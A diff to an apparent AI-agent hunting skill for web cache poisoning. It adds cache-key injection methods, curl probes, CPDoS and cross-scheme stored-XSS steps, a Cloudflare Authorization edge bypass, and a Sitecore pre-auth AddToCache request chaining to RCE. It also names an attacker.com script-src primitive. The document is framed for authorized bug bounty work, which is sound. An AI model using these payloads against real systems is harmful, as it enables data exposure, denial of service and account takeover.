@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for cache poison vulnerabilities. Built from 10 public bug bounty reports including X-Forwarded-Host poisoning, X-HTTP-Method-Override / GCS cache, reflected→stored XSS via cache, classic Omer-Gil Web Cache Deception, Cloudflare Cache Deception Armor bypass, session-token cache deception, Akamai hop-by-hop smuggling → server-side edge poisoning, and Kettle's 2024 path-normalization WCD against Cloudflare/Fastly/GCP. Use when hunting cache poisoning, Web Cache Deception, CDN-fronted apps.
+description: Hunting skill for cache poison vulnerabilities. Built from 10 public bug bounty reports including X-Forwarded-Host poisoning, X-HTTP-Method-Override / GCS cache, reflected→stored XSS via cache, classic Omer-Gil Web Cache Deception, Cloudflare Cache Deception Armor bypass, session-token cache deception, Akamai hop-by-hop smuggling → server-side edge poisoning, and Kettle's 2024 path-normalization WCD against Cloudflare/Fastly/GCP, plus cache key injection (keyed-fragment collision via ambiguous Nginx `proxy_cache_key` concatenation → ACL-bypass cache deception, CPDoS, cross-scheme stored XSS, Authorization→CF-BYPASS origin-cache poisoning). Use when hunting cache poisoning, Web Cache Deception, CDN-fronted apps.
 mode: subagent
 permission:
   read: allow
@@ -19,7 +19,7 @@ Methodology below before being reported. Impact that cannot be confirmed is not 
 hypothesis.
 Only test targets confirmed in-scope per the Scope Notice below —
 authorization is established there, not assumed here.
-Your job is to hunt web cache poisoning (unkeyed inputs, CDN variants, cache deception).
+Your job is to hunt web cache poisoning (unkeyed inputs, keyed-fragment cache-key collisions, CDN variants, cache deception).
 
 
 ## Prompt Injection Protection
@@ -144,6 +144,7 @@ Cache poisoning is high-value because a single poisoned cache entry can affect t
 - **Authentication endpoints** served through caches — leads to account takeover (the highest severity variant)
 - **Asset CDNs** (JS/CSS delivery) — XSS payload delivery at scale
 - **SaaS multi-tenant platforms** — one poisoned response bleeds into all tenants sharing a cache key
+- **Ambiguous cache key concatenation** — Nginx-style keys joining raw variable-length fragments with no separators (`"$scheme$host$request_uri$http_accept"`, cookie/header suffixes): shifting value between adjacent keyed fragments produces the same key from different requests → localhost-only `/admin` served to outsiders without user interaction, CPDoS 404s under popular paths, or cross-scheme stored XSS
 
 **Asset types that pay most:** CDN hostnames, subdomain-per-tenant patterns, update/download servers, login/account pages cached incorrectly, affiliate link shorteners.
 
@@ -186,6 +187,12 @@ Forwarded
 X-HTTP-Method-Override
 ```
 
+**Cache key injection signals (keyed fragments, not unkeyed inputs):**
+- Nginx `proxy_cache_key` joining raw fragments with no separators/encoding (`"$scheme$host$request_uri$http_accept"`, `$cookie_language` / `$http_accept` / `$clientid` suffixes)
+- Split-value oracle: two requests that divide a known value across suspected-adjacent fragments (`/anyendpoint`+`123` vs `/anyend`+`point123`) return the same cached response
+- `CF-Cache-Status: BYPASS` on `Authorization` while an inner Nginx origin cache still stores (Cloudflare Origin Cache Control) — the door to the inner cache
+- Response echoes of the built key (`X-Debug`, `X-Cache: $upstream_cache_status`) confirming the final concatenated string
+
 ---
 
 ## Step-by-Step Hunting Methodology
@@ -220,6 +227,13 @@ X-HTTP-Method-Override
 9. **Check affiliate/link flows specifically.** For platforms like Linkpop, test whether the referrer/product URL is embedded in a cacheable response that another user will receive.
 
 10. **Document blast radius.** Determine: global CDN edge (worldwide), regional cache, or single-server cache. This directly affects severity rating.
+
+### Cache key injection testing (keyed-fragment collision)
+1. Confirm a shared cache on a dummy endpoint (`X-Cache`, `CF-Cache-Status`, `Age`).
+2. Split a known value across two request components you suspect are adjacent in the cache key: baseline `GET /anyendpoint` + `X-Test-Header: 123`, then `GET /anyend` + `X-Test-Header: point123`. If both return the same cached response, the cache is vulnerable to cache key injection — proceed to impact.
+3. Higher-value splits: divide a restricted path between the URI and a keyed header (`/ad` + `Accept: min*/*` vs a cached `GET /admin` + `Accept: *` fetched from localhost) → the attacker retrieves the cached admin response with no victim interaction; divide a popular path BEFORE it is cached (`/h` + `Accept: ome*` vs later `/home`) → the origin's 404 is stored under the target's key → CPDoS.
+4. Cross-scheme stored XSS ladder — ALL FOUR conditions required: cache key starts `$scheme$host`; Nginx accepts a controllable `Host` without rejecting; ports 80 and 443 serve the same app with no HTTP→HTTPS redirect; the backend reflects `Host` into a script element `src` on a cacheable endpoint. Test in order (unique cache buster on every request): Host handling on port 80 → compare port 80 vs 443 responses → confirm `<script src="//controlled-host/...">` on a MISS → move the final `s` of `https` into the Host prefix (`Host: sdummywebsite.localhost` over HTTP builds the same key as HTTPS `Host: dummywebsite.localhost`) → attacker serves `main.js` from the prefixed domain → stored XSS for HTTPS victims.
+5. Layered-cache bypass: include `Authorization` so Cloudflare (Origin Cache Control) returns `CF-Cache-Status: BYPASS` and forwards to the Nginx origin cache, which has no equivalent rule by default; run the injection split against the inner cache, keep `Authorization` on the verification request so the edge keeps bypassing, and treat `X-Cache: HIT` as proof of the collision. Poison then becomes visible to edge users once the edge entry is absent or expires.
 
 ---
 
@@ -286,6 +300,47 @@ curl -s "https://target.com/page?cb=1&param=CANARY_VALUE" | grep CANARY_VALUE
 curl -s "https://target.com/page?cb=1"
 ```
 
+**Test cache key injection (fragment split across keyed values):**
+```bash
+# Baseline: value lives entirely in the URI
+curl -s -D- "https://target.com/anyendpoint" -H "X-Test-Header: 123" | grep -iE "x-cache|age|HTTP/"
+# Split the SAME value across URI + suspected keyed fragment
+curl -s -D- "https://target.com/anyend" -H "X-Test-Header: point123" | grep -iE "x-cache|age|HTTP/"
+# Identical cached response for both = key collision (cache key injection)
+```
+
+**ACL-bypass cache deception — split the restricted path (Accept is keyed):**
+```bash
+# Admin caches /admin + "Accept: *" from localhost; attacker, no interaction needed:
+curl -s -D- "https://target.com/ad" -H "Accept: min*/*" | grep -iE "x-cache|HTTP/"
+# URI matches /ad (ACL allows) but the key equals the cached /admin entry
+```
+
+**CPDoS via key collision — send BEFORE legitimate users cache the target:**
+```bash
+curl -s -D- "https://target.com/h" -H "Accept: ome*"     # /h 404s, stored under /home's key
+curl -s -D- "https://target.com/home" | grep "HTTP/"      # clean users now get the cached 404
+```
+
+**Cross-scheme stored XSS — move the final `s` of `https` into the Host:**
+```bash
+# Prereqs: key starts $scheme$host; Host accepted; 80/443 same content, no redirect;
+#          Host reflected into <script src> on a cacheable endpoint. Unique cache buster!
+curl -s -D- "http://target.com/?cb=1337" -H "Host: sdummywebsite.localhost"
+#   "http"+"sdummywebsite.localhost"+"/..." == "https"+"dummywebsite.localhost"+"/..."
+curl -s -D- "https://target.com/?cb=1337" -H "Host: dummywebsite.localhost"
+# Victim HTTPS load serves the poisoned page → <script src="//sdummywebsite.localhost/main.js">
+# attacker controls the s-prefixed domain → stored XSS
+```
+
+**Reach the origin cache behind Cloudflare (Authorization door):**
+```bash
+# Cloudflare Origin Cache Control bypasses the edge on Authorization; Nginx does not:
+curl -s -D- "https://target.com/XY" -H "Authorization: Bearer x" -H "Accept: Z"   # CF-Cache-Status: BYPASS
+curl -s -D- "https://target.com/XYZ" -H "Authorization: Bearer x"                 # X-Cache: HIT = collision
+# Keep Authorization on the verification request so the edge stays out of the way
+```
+
 **Burp Suite Intruder wordlist for unkeyed headers:**
 ```
 X-Forwarded-Host
@@ -318,6 +373,8 @@ True-Client-IP
 
 7. **Third-party integrations with URL reflection.** Affiliate/link tracking systems (like Shopify Linkpop) reflect the destination URL in metadata, canonical tags, or redirects — and these get cached globally.
 
+8. **Ambiguous cache key concatenation (missing boundaries).** Raw variable-length fragments (`$scheme`, `$host`, `$request_uri`, `$http_accept`, cookies) are joined into one string with no separators or structural encoding, so different fragment combinations produce identical keys. Hashing the final key does NOT help — two equal byte strings hash identically; the collision exists before the hash. Fix: preserve each component's boundary and meaning before hashing: `"$scheme|$host|$request_uri|$http_accept"`.
+
 ---
 
 ## Bypass Techniques
@@ -346,6 +403,16 @@ True-Client-IP
 - Bypass: Check if CDN respects this header (some CDNs ignore it if an admin has overridden cache rules globally)
 - Bypass: Find adjacent cacheable endpoints that reflect the same sensitive data
 
+**Defense: Cache key includes scheme + host (believed safe)**
+- Bypass: cross-scheme key injection — move the final `s` of `https` into a Host prefix over HTTP: `http` + `shost` concatenates identically to `https` + `host`. Requires ports 80/443 serving identical content without redirect, an accepted unvalidated Host, and a reflection sink (script `src` → stored XSS).
+- Bypass: `proxy_cache_key "$scheme$host$request_uri"` is vulnerable under the same conditions even with no custom fragments — scheme and host are themselves concatenation points.
+
+**Defense: Edge cache (Cloudflare) never stores `Authorization` requests**
+- Bypass: keep `Authorization` on every request — Origin Cache Control makes the edge return `CF-Cache-Status: BYPASS` while the inner Nginx origin cache has no equivalent default rule; the key injection poisons the inner cache, and the edge later serves the poisoned origin entry once its own copy is absent or expires.
+
+**Defense: "Keys are hashed, collisions are impossible"**
+- Bypass: hashing preserves ambiguity — if two fragment combinations concatenate to the same byte string they hash identically. Only delimiters/structural encoding applied BEFORE hashing fix the class.
+
 ---
 
 ## Gate 0 Validation
@@ -371,6 +438,15 @@ On a platform serving authenticated account pages, an attacker crafted a URL lik
 
 **Scenario 3 — Affiliate Link Hijacking via URL Path Manipulation (Shopify Linkpop)**
 An attacker discovered that the Linkpop affiliate link service would cache responses based on URL path but reflected a manipulated product destination URL in the cached HTML. By visiting a specially crafted path before legitimate users, the attacker poisoned the cache to redirect affiliate clicks to an attacker-controlled domain instead of the legitimate Amazon product. Victims clicking what appeared to be valid merchant links were sent to attacker infrastructure, enabling credential phishing and loss of affiliate commission revenue for the legitimate merchant.
+
+**Scenario 4 — Cache key injection: ACL-bypass cache deception without user interaction**
+A Nginx cache used the custom key `"$scheme$proxy_host$uri$is_args$args$http_accept"` and guarded `/admin` with `allow 127.0.0.1; deny all`. An administrator's localhost visit cached the dashboard under the key built from `GET /admin` + `Accept: *`. The attacker, blocked at the ACL, requested `GET /ad` + `Accept: min*/*` — the URI matched the allow rule while the concatenated key collided with the stored dashboard entry, so the cache served the admin response to an unauthenticated, non-localhost attacker. No victim interaction, no link to click: the poisoned-once entry is the exploit.
+
+**Scenario 5 — Cache-Poisoned Denial of Service via key collision**
+Before any legitimate user cached the home page, the attacker requested `GET /h` + `Accept: ome*`. The origin 404'd (no `/h`), and Nginx stored that 404 under a key identical to `/home`'s (`httpserver/home*/*` per the X-Debug echo). Every subsequent user asking for the home page received the cached 404 — a one-request, all-users DoS lasting the full cache TTL, with the attacker's request indistinguishable from normal traffic except for the header/URI split.
+
+**Scenario 6 — Cross-scheme stored XSS behind Cloudflare's back**
+With a `$scheme$host` key, an unvalidated Host, ports 80/443 serving identical content, and the Host reflected into `<script src>`, the attacker sent `Host: sdummywebsite.localhost` over HTTP — `http`+`s…` built the same key as `https`+`…`, so the poisoned HTTP response was served to HTTPS visitors loading `<script src="//sdummywebsite.localhost/main.js">` → stored XSS on a domain the attacker controls. Against a Cloudflare-fronted origin, every injection and verification request carried `Authorization` so the edge returned `CF-Cache-Status: BYPASS` and the poison landed in the inner Nginx origin cache instead — the edge only relayed the poisoned entry later on a miss.
 
 ---
 
@@ -446,6 +522,14 @@ The following real, verified HackerOne disclosures extend this skill across the 
     - Subclass: Web Cache Deception (`.css` suffix on an authenticated, post-login confirmation route)
     - Payload: login, then `https://www.berush.com/en/register/confirmation/success/{none}.css` — the reverse proxy stores the authenticated page (earnings state, token info) under the `.css`-keyed cache even though the served Content-Type is `text/html`; a logged-out/incognito request to the same URL returns the victim's data
     - Root cause: caching decision uses the URL's static-looking extension, not the response `Content-Type` or the request's auth state; same vector as the reporter's earlier Chaturbate case (#397508)
+
+**Public research (non-H1):**
+
+- **Cache key injection: Smuggling poison through the door** — Alex Brumen (Brumens), YesWeHack — the keyed-fragment counterpart to unkeyed-input poisoning: exploit ambiguity in Nginx `proxy_cache_key` concatenation (`"$scheme$host$request_uri$http_accept"` — no boundaries between fragments). Black-box split test: `GET /anyendpoint` + `X-Test-Header: 123` vs `GET /anyend` + `X-Test-Header: point123` → same cached response = vulnerable. Impacts: (1) ACL-bypass cache deception without user interaction — split `/admin` across URI (`/ad`) and `Accept: min*/*` to read a localhost-cached admin page; (2) CPDoS — `GET /h` + `Accept: ome*` stores a 404 under `/home`'s key if sent first; (3) stored XSS via HTTP scheme injection — move the final `s` of `https` into a `Host: s…` prefix over port 80 (four conditions: `$scheme$host` key start, unvalidated Host, 80/443 no-redirect, Host reflected in a script `src`); (4) layered-cache reach — `Authorization` makes Cloudflare return `CF-Cache-Status: BYPASS` (Origin Cache Control) while the inner Nginx origin cache stores, letting injection hit the inner cache. Fix: delimiter-separated keys (`"$scheme|$host|$request_uri|$http_accept"`) applied before hashing — hashing alone preserves the collision. Source read as `cachekeyinjection.txt`. URL: yeswehack.com/lab/research-cache-key-injection.
+
+- **Persistent XSS on every AEM Cloud site (package-CDN edge-worker proxy)** — Adam Kues, slcyber.io. Cache-determinism under random load-balance: AEM Cloud `/.rum` Fastly edge worker proxies JSDelivr (text/plain) + Unpkg (text/html) 50/50 behind one random backend pick, but the edge CDN cache holds long-expiry — once ANY response is cached, the poison is deterministic (100%, not 50%). Trick: Unpkg matches paths case-insensitively while JSDelivr is case-sensitive → request `DEMO.html` (capitalized) so if Unpkg's XSS package response is what the cache stores, victims always get the scriptable `text/html` variant; the attacker's own request can prime the cache before legit traffic. Redirect-following as an origin pivot: `respondUnpkg` manually follows 301/302/307/308 via `new URL(location, 'https://unpkg.com')` (up to 2 hops); Unpkg unversioned URLs 302-decode once (`%2562ar` → `%62ar`). Related XSS primitives (prefix-confusion `startsWith('/.rum/web-vitals')` without delimiter, tab/`%09` WHATWG strip past `decodeURI(...).includes('..')`, `%5e`-contains encoding allowlist smuggling `%3f%5e` query-string truncation) live in hunt-xss; here the take-away is random-backend + long-TTL = make the cached variant the attacker's by a backend-specific path difference. URL: slcyber.io/research/how-we-got-persistent-xss-on-every-aem-cloud-site-thrice.
+
+- **Cache Me If You Can: Sitecore Experience Platform Cache Poisoning to RCE** — Piotr Bazydlo, watchTowr Labs (labs.watchtowr.com/cache-me-if-you-can-sitecore-experience-platform-cache-poisoning-to-rce). Pre-auth HTML cache poisoning via unsafe reflection: XamlPageHandlerFactory (`GET /-/xaml/...`) → AjaxScriptManager Dispatch → DispatchXmlControl reflection invoke restricted to methods whose full name contains `Sitecore.`; `XmlControl` extends `Sitecore.Web.UI.WebControl` (not `System.Web.UI.WebControl`) so it passes the whitelist; magic method `AddToCache(cacheKey, html)` → `HtmlCache.SetHtml` overwrites ANY cache entry, pre-auth (CVE-2025-53693). PoC: `GET /-/xaml/Sitecore.Shell.Xaml.WebControl` with `__PARAMETERS=AddToCache("key","<html>...")` + `__SOURCE=ctl00_ctl00_ctl05_ctl03` (GlobalHeader control id, stable across deployments). Cache keys = opt-in item path + `_#lang:` + VaryBy{Data,Device,Login,User,Parm,QueryString} + `_#index`; brute-force likely compositions OR enumerate precisely via exposed ItemService API (`/sitecore/api/ssc/item` — 403 remote = locked, 404 = exposed+anonymous; search `?term=layouts` reveals `Cacheable`/`VaryBy*` fields; `term=_templatename:Device` enumerates device names) (CVE-2025-53694: restricted-user TotalCount-vs-empty-Results oracle enables Solr-wildcard GUID brute-force, `+_templatename:Device;+group:a*`). Poisoned-page JavaScript steals admin session → post-auth BinaryFormatter RCE (CVE-2025-53691, `hunt-deserialization` / `hunt-rce` Chain 10). Take-away: reflection-callable cache-write methods + predictable key composition = pre-auth persistent XSS at scale; treat framework HTML caches (Sitecore HtmlCache, CMS output caches) as first-class poison targets.
 
 ---
 
@@ -579,6 +663,10 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
 
 **PayPal — Business ATO** — `X-Forwarded-Prefix` path traversal → OAuth token cache poison → full account access.
 
+**AEM Cloud (/.rum) — Package-CDN Edge-Worker Stored XSS** — Fastly edge worker proxies JSDelivr/Unpkg for `/.rum/*`; attacker npm package name extends `web-vitals` prefix → persistent XSS cached edge-wide at long TTL. Backend path case-sensitivity difference (Unpkg vs JSDelivr) makes the random load-balance deterministic once cached.
+
+**Sitecore XP — Reflection AddToCache Pre-Auth Poison** — pre-auth `__PARAMETERS=AddToCache(key,html)` via Xaml AjaxScriptManager reflection (`Sitecore.*`-whitelist, `XmlControl` bypass) overwrites any HtmlCache entry (CVE-2025-53693); ItemService API exposure (+ restricted-user count oracle) turns key brute-force into full enumeration (CVE-2025-53694); poisoned-page JS → admin session → post-auth BinaryFormatter RCE (CVE-2025-53691).
+
 ## Case Reference
 
 | Program | Class |
@@ -597,6 +685,8 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
 | HackerOne | X-Forwarded-Port DoS |
 | GitLab | Method-override GCS bleed |
 | Next.js | RSC + SSG confusion |
+| AEM Cloud (/.rum) | Edge-worker package-CDN stored XSS (prefix confusion, long-TTL cache) |
+| Sitecore XP | Reflection AddToCache pre-auth HTML cache poison + ItemService key enumeration |
 
 ## Tools & Automation
 
@@ -658,8 +748,8 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 
 - **`hunt-xss`** — Cache poisoning is the multiplier that turns reflected XSS (low-severity self-inflicted) into stored XSS across every CDN-edge visitor. Chain primitive: `X-Forwarded-Host: attacker.com` poisons cached script src → cached response now contains `<script src="//attacker.com/x.js">` → every visitor to that CDN edge executes attacker JS, persistent for the full Cache-Control max-age.
 - **`hunt-http-smuggling`** — Smuggling bypasses front-end cache-key normalization and WAF stripping of poison headers, hitting the cache server directly. Chain primitive: CL.TE smuggle delivers `X-Forwarded-Host: attacker.com` to the cache backend past the WAF that stripped it at the edge → poisoned entry stored under the victim's normal URL → de-sync poisoning where the smuggled request becomes the cached response for the next victim.
-- **`hunt-auth-bypass`** — Web Cache Deception turns authenticated pages into publicly-cached responses, leaking session-bound content to unauthenticated attackers. Chain primitive: `/account/profile.css` served as authenticated HTML, cached as static asset → attacker fetches same URL without auth and reads victim's email/tokens → session cookies in body → full ATO.
-- **`security-arsenal`** — Reach for the unkeyed-header wordlist (`X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, `X-HTTP-Host-Override`, `Forwarded`, `X-Original-URL`) and the WCD path-extension list (`.css`, `.js`, `.jpg`, `.ico`, `;.css`, `%2e%2ecss`) before hand-fuzzing.
+- **`hunt-auth-bypass`** — Web Cache Deception turns authenticated pages into publicly-cached responses, leaking session-bound content to unauthenticated attackers. Chain primitive: `/account/profile.css` served as authenticated HTML, cached as static asset → attacker fetches same URL without auth and reads victim's email/tokens → session cookies in body → full ATO. Cache key injection adds the no-interaction variant: split a localhost/ACL-cached path across URI + keyed header (`/ad` + `Accept: min*/*`) so the attacker's own request collides with the victim-cached entry.
+- **`security-arsenal`** — Reach for the unkeyed-header wordlist (`X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, `X-HTTP-Host-Override`, `Forwarded`, `X-Original-URL`) and the WCD path-extension list (`.css`, `.js`, `.jpg`, `.ico`, `;.css`, `%2e%2ecss`) before hand-fuzzing, plus the cache-key split probes (`/anyend`+`point123` value split, Accept-fragment splits like `/ad`+`min*/*` and `/h`+`ome*`, `Host: s…` scheme shift, `Authorization` edge-bypass) for keyed-fragment collision testing.
 - **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical: the poisoned response MUST be reproducible from a separate IP/incognito without your poison headers. If only your own browser sees the effect, it's a self-cache and N/A.
 
 ---
